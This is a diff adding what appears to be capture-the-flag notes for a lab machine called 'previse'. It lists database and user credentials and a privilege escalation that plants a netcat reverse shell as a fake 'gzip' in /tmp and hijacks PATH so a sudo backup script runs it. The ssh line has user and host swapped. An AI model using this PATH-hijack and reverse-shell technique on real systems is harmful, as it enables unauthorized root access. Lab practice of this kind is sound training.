@@ -1,0 +1,19 @@
+DB:
+	$host = 'localhost';
+	$user = 'root';
+	$passwd = 'mySQL_p@ssw0rd!:)';
+	$db = 'previse';
+
+user: m4lwhere
+pass: ilovecody112235!
+
+--> ssh 10.10.11.104@m4lwhere
+cd /tmp
+echo "nc ip port -e /bin/bash" > gzip
+chmod 777 gzip
+cd /otp/scripts
+export PATH=/tmp:/$PATH
+#echo $PATH
+sudo ./access_backup.sh
+--> nc -lvp port
+python -c "import pty;pty.spawn('/bin/bash')"
